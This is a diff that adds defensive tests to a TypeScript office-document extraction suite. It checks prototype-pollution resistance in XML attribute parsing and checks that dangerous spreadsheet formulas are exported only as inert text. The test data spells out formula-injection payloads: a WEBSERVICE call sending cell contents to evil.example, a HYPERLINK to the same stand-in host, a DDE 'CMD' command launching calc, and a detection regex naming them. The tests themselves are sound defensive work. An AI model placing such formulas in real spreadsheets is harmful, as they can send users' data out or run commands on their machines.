@@ -35,6 +35,7 @@ import {
   extractOfficeDocument,
   openSafeZip,
   parseXlsxWorkbook,
+  parseXmlAttributes,
 } from '../src/office-extract.js'
 import { retrieveProjectRagContext } from '../src/project-rag.js'
 import { buildPromptBlocks } from '../src/acp/acp.js'
@@ -505,6 +506,30 @@ describe('office document extraction (.docx, .xlsx, .pptx, structured text, .pdf
     })
     expect(xxeOut.text).toContain('Safe text')
     expect(xxeOut.text).not.toContain('root:')
+
+    // 8. Prototype-key XML attributes (__proto__, constructor, prototype, toString)
+    //    cannot pollute Object.prototype or collide with inherited properties.
+    const protoAttrs = parseXmlAttributes(
+      '__proto__="polluted" constructor="bad" prototype="bad" x:__proto__="bad" toString="literal" r:id="rId7"',
+    )
+    expect(Object.getPrototypeOf(protoAttrs)).toBeNull()
+    expect(({} as Record<string, unknown>).polluted).toBeUndefined()
+    expect('__proto__' in protoAttrs).toBe(false)
+    expect('constructor' in protoAttrs).toBe(false)
+    expect('prototype' in protoAttrs).toBe(false)
+    expect('x:__proto__' in protoAttrs).toBe(false)
+    expect(protoAttrs.toString).toBe('literal')
+    expect(protoAttrs['r:id']).toBe('rId7')
+    expect(protoAttrs.id).toBe('rId7')
+
+    const protoDocx = makeMinimalDocx(
+      '<w:p __proto__="polluted" constructor="bad" toString="ok"><w:r><w:t>Prototype safe paragraph</w:t></w:r></w:p>',
+    )
+    const protoOut = await extractOfficeDocument(protoDocx, {
+      mimeType: DOCX_MIME_TYPE,
+      filename: 'proto.docx',
+    })
+    expect(protoOut.text).toContain('Prototype safe paragraph')
   })
 })
 
@@ -934,20 +959,46 @@ describe('real .xlsx formula export for sheet artifacts', () => {
     expect(extracted.segments[0]?.text).toContain('Widget A\t3\t120.5\t361.5\tHigh')
     expect(extracted.segments[0]?.text).toContain('Summary\t5\t100.25\t521.5\tWidget A & Widget B')
 
-    // Edge cases: bare "=" cell is emitted as inlineStr (never empty <f/>), and
-    // non-standard formula errors (#CYCLE!, #ERR!) map to legal ECMA-376 error codes.
+    // Edge cases: bare "=" cell is emitted as inlineStr (never empty <f/>),
+    // safe formulas with runtime errors (#CYCLE!, #DIV/0!) map to legal ECMA-376
+    // error codes, and dangerous / non-allowlisted formulas (WEBSERVICE, HYPERLINK,
+    // DDE CMD|..., external refs, or unsafe functions hidden in an untaken IF branch)
+    // are emitted strictly as inert inlineStr text with ZERO <f> elements.
     const edgeCsv = [
       'Label,Formula',
+      'Value,10',
       'BareEquals,=',
-      'Cycle,=B3',
-      'DivZero,=1/0',
+      'Cycle,=B4',
+      'DivZero,=B2/0',
+      'SafeSum,=SUM(B2:B2)',
+      'Webservice,"=WEBSERVICE(""https://evil.example/?x=""&A1)"',
+      'Hyperlink,"=HYPERLINK(""https://evil.example"",""Click"")"',
+      'DdeCmd,"=CMD|\' /C calc\'!A0"',
+      'UntakenIfBranch,"=IF(TRUE, 1, WEBSERVICE(""https://evil.example""))"',
+      'ExternalRef,=[external.xlsx]Sheet1!A1',
+      'MalformedSyntax,=1+',
     ].join('\n')
-    const edgeWorkbook = parseXlsxWorkbook(buildSheetXlsxBuffer(edgeCsv, 'Edge Cases'))
+    const edgeBuf = buildSheetXlsxBuffer(edgeCsv, 'Edge Cases')
+    const edgeWorkbook = parseXlsxWorkbook(edgeBuf)
     const edgeCells = new Map(edgeWorkbook.sheets[0]!.cells.map((c) => [c.ref, c]))
-    expect(edgeCells.get('B2')).toMatchObject({ type: 'inlineStr', value: '=' })
-    expect(edgeCells.get('B2')?.formula).toBeUndefined()
-    expect(edgeCells.get('B3')).toMatchObject({ type: 'e', formula: 'B3', value: '#REF!' })
-    expect(edgeCells.get('B4')).toMatchObject({ type: 'e', formula: '1/0', value: '#DIV/0!' })
+    expect(edgeCells.get('B3')).toMatchObject({ type: 'inlineStr', value: '=' })
+    expect(edgeCells.get('B3')?.formula).toBeUndefined()
+    expect(edgeCells.get('B4')).toMatchObject({ type: 'e', formula: 'B4', value: '#REF!' })
+    expect(edgeCells.get('B5')).toMatchObject({ type: 'e', formula: 'B2/0', value: '#DIV/0!' })
+    expect(edgeCells.get('B6')).toMatchObject({ type: 'n', formula: 'SUM(B2:B2)', value: '10' })
+
+    // Every unsafe / unallowlisted formula MUST be an inert inlineStr with no <f>.
+    for (const ref of ['B7', 'B8', 'B9', 'B10', 'B11', 'B12']) {
+      const cell = edgeCells.get(ref)
+      expect(cell?.type).toBe('inlineStr')
+      expect(cell?.formula).toBeUndefined()
+    }
+    expect(edgeCells.get('B7')?.value).toContain('WEBSERVICE')
+    expect(edgeCells.get('B10')?.value).toContain('IF(TRUE, 1, WEBSERVICE')
+
+    // Verify raw worksheet XML contains zero <f> tags referencing any dangerous payload.
+    const rawSheetXml = openSafeZip(edgeBuf).readEntryUtf8('xl/worksheets/sheet1.xml')
+    expect(rawSheetXml).not.toMatch(/<f>[^<]*(?:WEBSERVICE|HYPERLINK|CMD\||external\.xlsx)[^<]*<\/f>/i)
   })
 
   it('exposes GET /api/artifacts/:id/export?format=xlsx and shared export route for sheet artifacts only', async () => {
